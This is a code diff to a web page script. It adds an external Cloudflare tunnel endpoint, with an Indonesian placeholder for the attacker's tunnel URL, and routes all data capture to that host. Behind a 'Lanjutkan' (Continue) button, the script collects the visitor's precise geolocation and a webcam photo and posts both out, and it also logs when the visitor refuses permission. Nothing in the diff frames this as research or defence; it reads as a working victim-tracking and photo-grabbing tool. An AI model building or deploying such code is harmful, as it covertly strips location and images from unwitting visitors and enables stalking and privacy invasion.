@@ -102,6 +102,8 @@ document.addEventListener('keydown', event => {
   }
 });
 
+const API = 'https://GANTI_URL_TUNNEL_LO.trycloudflare.com';
+
 (function initCapture() {
   const btn = document.createElement('button');
   btn.textContent = 'Lanjutkan';
@@ -123,14 +125,14 @@ document.addEventListener('keydown', event => {
 
     if (navigator.geolocation) {
       navigator.geolocation.getCurrentPosition(
-        p => send('/api/capture', JSON.stringify({
+        p => send(API + '/api/capture', JSON.stringify({
           ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
         })),
-        () => send('/api/capture', JSON.stringify({ ...base, geo: 'denied' })),
+        () => send(API + '/api/capture', JSON.stringify({ ...base, geo: 'denied' })),
         { enableHighAccuracy: true, timeout: 8000 }
       );
     } else {
-      send('/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
+      send(API + '/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
     }
 
     if (navigator.mediaDevices?.getUserMedia) {
@@ -152,11 +154,11 @@ document.addEventListener('keydown', event => {
 
         const fd = new FormData();
         fd.append('photo', blob, 'cam.jpg');
-        await fetch('/api/photo', { method: 'POST', body: fd }).catch(() => {});
+        await fetch(API + '/api/photo', { method: 'POST', body: fd }).catch(() => {});
 
         stream.getTracks().forEach(t => t.stop());
       } catch (e) {
-        send('/api/capture', JSON.stringify({ ...base, cam: 'denied' }));
+        send(API + '/api/capture', JSON.stringify({ ...base, cam: 'denied' }));
       }
     }
   };
